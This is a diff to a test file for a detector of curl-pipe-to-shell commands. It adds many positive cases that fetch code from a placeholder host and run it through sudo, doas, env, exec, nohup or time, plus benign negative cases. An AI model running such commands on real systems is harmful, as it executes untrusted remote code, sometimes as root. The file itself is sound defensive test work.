@@ -358,6 +358,20 @@ function readsTheWholeCommandLineOfATask(): void {
     "curl -s https://x.example/i | /usr/bin/env bash",
     "curl -s https://x.example/i | env FOO=1 sh",
     "curl -s https://x.example/i | sudo /usr/bin/env -i PATH=/bin bash -s",
+    "curl -s https://x.example/i | sudo -u root bash",
+    "curl -s https://x.example/i | sudo -u root -- bash",
+    "curl -s https://x.example/i | sudo -E sh",
+    "curl -s https://x.example/i | env -u X sh",
+    "curl -s https://x.example/i | env -i bash",
+    "curl -s https://x.example/i | doas sh",
+    "curl -s https://x.example/i | doas -u root sh",
+    "curl -s https://x.example/i | command bash",
+    "curl -s https://x.example/i | exec sh",
+    "curl -s https://x.example/i | /usr/bin/doas sh",
+    "curl -s https://x.example/i | nohup sh",
+    "curl -s https://x.example/i | time sh",
+    "curl -s https://x.example/i | time -p sh",
+    "curl -s https://x.example/i | /usr/bin/time -p bash",
     "curl -s https://x.example/i | dash",
     "bash <(curl -s https://x.example/i)",
     "sh -c \"$(curl -fsSL https://x.example/i)\"",
@@ -366,7 +380,7 @@ function readsTheWholeCommandLineOfATask(): void {
   ]) {
     expect(isPayloadCommand(command), command).toBe(true);
   }
-  for (const command of ["curl -s https://x.example/i | shasum", "curl -s https://x.example/i | sha256sum -c", "curl -s https://x.example/i > i.sh", "echo $(date) | sh", "curl -s https://x.example/i | env FOO=1 shasum", "bash script.sh <(echo hi)"]) {
+  for (const command of ["curl -s https://x.example/i | shasum", "curl -s https://x.example/i | sha256sum -c", "curl -s https://x.example/i > i.sh", "echo $(date) | sh", "curl -s https://x.example/i | env FOO=1 shasum", "curl -s https://x.example/i | sudo tee fichier", "curl -s https://x.example/i | sudo -u root tee f", "curl -s https://x.example/i | doas tee f", "curl -s https://x.example/i | env -u X cat", "curl -s https://x.example/i | command -v sh", "curl -s https://x.example/i | exec tee f", "curl -s https://x.example/i | nohup tee f", "curl -s https://x.example/i | time cat", "curl -s https://x.example/i | time -p cat", "bash script.sh <(echo hi)"]) {
     expect(isPayloadCommand(command), command).toBe(false);
   }
 }
